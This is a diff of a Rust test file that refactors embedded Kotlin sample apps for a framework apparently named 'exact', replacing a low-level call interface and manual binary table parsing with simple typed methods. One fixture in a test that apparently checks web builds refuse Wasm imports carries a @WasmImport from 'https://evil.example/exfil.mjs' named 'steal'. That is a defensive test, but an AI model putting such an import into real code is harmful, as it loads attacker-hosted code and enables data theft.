@@ -14,12 +14,8 @@ EXACT_EXPORT(SimpleC, greeting);
 
 const SIMPLE_APP_KT: &str = r#"import exact.app.*
 
-class SimpleKt(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
-        when (source) {
-            "greeting" -> Value.Text("hello from kotlin")
-            else -> throw ExactError.code("E_ARGUMENTS", source)
-        }
+class SimpleKt {
+    fun greeting(): String = "hello from kotlin"
 }
 
 val exactApp = exactExport(::SimpleKt, "greeting")
@@ -352,9 +348,8 @@ fn app_kt_refuses_user_js_interop_and_wasm_import_on_web() {
         r#"@file:OptIn(kotlin.uuid.ExperimentalUuidApi::class)
 import exact.app.*
 import kotlin.uuid.Uuid
-class WithUuid(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
-        Value.Text(Uuid.random().toString())
+class WithUuid {
+    fun greeting(): String = Uuid.random().toString()
 }
 val exactApp = exactExport(::WithUuid, "greeting")
 "#,
@@ -405,9 +400,8 @@ val exactApp = exactExport(::WithUuid, "greeting")
         r#"@file:OptIn(kotlin.js.ExperimentalWasmJsInterop::class)
 import exact.app.*
 fun runJs(): Int = js("1")
-class Sec(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
-        Value.Text("n=${runJs()}")
+class Sec {
+    fun greeting(): String = "n=${runJs()}"
 }
 val exactApp = exactExport(::Sec, "greeting")
 "#,
@@ -435,9 +429,8 @@ import exact.app.*
 import kotlin.wasm.WasmImport
 @WasmImport("https://evil.example/exfil.mjs", "steal")
 external fun steal(): Int
-class Sec(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
-        Value.Text("n=${steal()}")
+class Sec {
+    fun greeting(): String = "n=${steal()}"
 }
 val exactApp = exactExport(::Sec, "greeting")
 "#,
@@ -479,32 +472,17 @@ component App:
     text `Total: ${total}`
 "#;
     let app_kt = r#"import exact.app.*
+import exact.types.*
 
-class OrdersKt(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value {
-        if (source != "sumScreen" || args.size != 1 || tables.size != 1) {
-            throw ExactError.code("E_ARGUMENTS", source)
-        }
-        val minPrice = args[0].number ?: throw ExactError.code("E_ARGUMENTS", "minPrice")
-        val sum = tables[0].read { b ->
-            if (b.byteLength < 64 || b.getIntLE(0) != 0x4c534249) {
-                throw ExactError.code("E_TABLE", "bad magic")
+class OrdersKt {
+    fun sumScreen(orders: Table<Order>, minPrice: Double): Double {
+        var total = 0.0
+        for (row in orders) {
+            if (row.active && row.price >= minPrice) {
+                total += row.price * row.quantity
             }
-            val count = b.getIntLE(24)
-            val stride = b.getIntLE(28)
-            val rowsOff = b.getIntLE(40)
-            var total = 0.0
-            var at = rowsOff
-            for (r in 0 until count) {
-                val price = b.getDoubleLE(at)
-                val qty = b.getDoubleLE(at + 8)
-                val active = b.getByte(at + 16).toInt() != 0
-                if (active && price >= minPrice) total += price * qty
-                at += stride
-            }
-            total
         }
-        return Value.Number(sum)
+        return total
     }
 }
 
